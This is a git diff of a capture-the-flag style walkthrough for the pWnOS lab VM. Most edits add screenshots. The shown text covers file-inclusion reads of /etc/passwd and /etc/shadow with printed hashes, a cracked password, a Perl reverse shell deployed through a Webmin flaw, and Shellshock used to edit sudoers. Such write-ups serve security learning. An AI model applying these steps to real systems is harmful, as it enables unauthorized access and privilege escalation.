@@ -119,8 +119,12 @@ Host script results:
 ```
 From the initial results and nse script we can see some services and was able to enumerate the SMB a bit gathering the domain name and version of Samba. 
 
+
+
 ### HTTP
 Now moving to the web service on port 80, The page presented me with a message stating "Welcome to pWnOS homepage!" and a next button that lead me to a page that provided hint based on your skill level. I decided to run **Dirb** to see what other content is available that could help. 
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/main-page.PNG)
+
 
 ```
 [root~]# dirb http://192.168.11.146/
@@ -156,7 +160,9 @@ END_TIME: Thu May 18 18:07:18 2017
 DOWNLOADED: 4612 - FOUND: 6
 
 ```
-The php directory looked interesting, so I decided to check it out which lead me to a **phpMyAdmin** but required credentials. SO moving back to the index page, while fuzzing the page found that the Name parameter was vulnerable to Cross-Site Scripting but that isn't going to help getting in the box. ![](https://raw.githubusercontent.com/wiki/ch33z-plz/Walkthrough/images/xss.png)
+The php directory looked interesting, so I decided to check it out which lead me to a **phpMyAdmin** but required credentials. SO moving back to the index page, while fuzzing the page found that the Name parameter was vulnerable to Cross-Site Scripting but that isn't going to help getting in the box.
+ 
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/xss.PNG)
 
 So I continued fuzzing the parameters and received the following error after putting a single tick on the back-end of the connect parameter: 
 
@@ -166,6 +172,8 @@ Warning: include(true\') [function.include]: failed to open stream: No such file
 Warning: include() [function.include]: Failed opening 'true\'' for inclusion (include_path='.:/usr/share/php:/usr/share/pear') in /var/www/index1.php on line 18
 ```
 Which made me believe that this was vulnerable to a file inclusion. I attempted to see if I could grab the  **/etc/passwd**, it returned with no issue and gives use the users on the system, that may come in handy later down the road.
+
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/lfi-mainpage.PNG)
 
 ```
 root:x:0:0:root:/root:/bin/bash 
@@ -199,6 +207,9 @@ yomama:x:1003:1003::/home/yomama:/bin/bash
 Not being able to get much else back from the site on port 80, I went back to my scan and noticed we had another web service on port 10000. Upon arrival I discovered it was Webmin! Doing some research for known exploits I came across this one on [[Exploit-db|https://www.exploit-db.com/exploits/2017/]], but instead of using the Perl script I decided to do it manually and verified it was vulnerable to a file inclusion by getting the passwd file again. For just giggles I wanted to see if there was a possibility of could grabbing the **/etc/shadow** file. 
 
 **WHAT!!! NO F'ing WAY!!!** it actually returned the shadow file to me.
+
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/webmin-shadow.PNG)
+
 ```
 root:$1$LKrO9Q3N$EBgJhPZFHiKXtK0QRqeSm/:14041:0:99999:7:::
 daemon:*:14040:0:99999:7:::
@@ -231,7 +242,7 @@ yomama:$1$tI4FJ.kP$wgDmweY9SAzJZYqW76oDA.:14041:0:99999:7:::
 
 Now that I have both the passwd and shadow file, I remember that SSH was available and maybe using  [John](http://www.openwall.com/john/) I can crack one of the users password that will allow access to ssh in. 
 
-It took about an 10 minutes using **rockyou.txt** but john ended up returning the user **vmware** with the password **h4ckm3**
+It took about 10 minutes using **rockyou.txt** wordlist for john to return the user **vmware** with the password **h4ckm3**
 
 ```
 [root~/Documents/pWnOS]# unshadow passwd.txt shadow.txt > pwnos-pass.txt
@@ -304,6 +315,8 @@ drwxr-xr-x  3 root root  4.0K 2008-06-12 09:55 www
 ```
 So now that I know that the Webmin is running as **root**, I just need to find a place to that I can write to and use the file inclusion to call that file. Looking back at the source code on Webmin I noticed it was using a .CGI. Doing so research I found that .[CGI](https://users.cs.cf.ac.uk/Dave.Marshall/PERL/node188.html#SECTION002012000000000000000) uses [perl]([perl](http://whatis.techtarget.com/fileformat/CGI-Common-gateway-interface-script), C#, or unix scripts. So I navigated to the /usr/share/webshells/perl directory and copied the perl reverse shell, changed the ip and port to 443, as well as the extension from pl to .cgi. Used wget to send it over to the web server. 
 
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/wget.PNG)
+
 ```
 [root~/Documents/pWnOS]# cp /usr/share/webshells/perl/perl-reverse-shell.pl mine.cgi
 Thu May 18:19:48:28
@@ -316,6 +329,8 @@ my $port = 443;
 ```
 
 Added executable permission to the file and using the Webmin exploit to call the reverse shell that I added to the vmware's home directory and once the shell connected I had root permission! ###**BOOM GAME OVER!!!**
+
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/reverse-shell.PNG)
 
 
 ## Privilege Escalation 2
@@ -342,6 +357,14 @@ print "<h2>Hello World!</h2>\n";
 
 Again I used the Webmin file inclusion to call the file I had created in the tmp directory and using [tamper data](https://addons.mozilla.org/en-US/firefox/addon/tamper-data/) I used  [shellshock](https://en.wikipedia.org/wiki/Shellshock_%28software_bug%29#CVE-2014-7186_and_CVE-2014-7187_Details) in the user-agent to add **vmware** to the **/etc/sudoers** file.
 
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/shellshock.PNG)
+
 
 Once it executed I was able to `sudo su` and was root!! 
+
+![](https://github.com/ch33z-plz/Walkthrough/blob/master/images/pWnOS/root-shellshock.PNG)
+
+# THANKS
+Thanks to **g0tm1lk** and the **vulnhub team** hosting this this vm and **bond00** for putting it together, it helped pass sometime on a bored day!
+
 
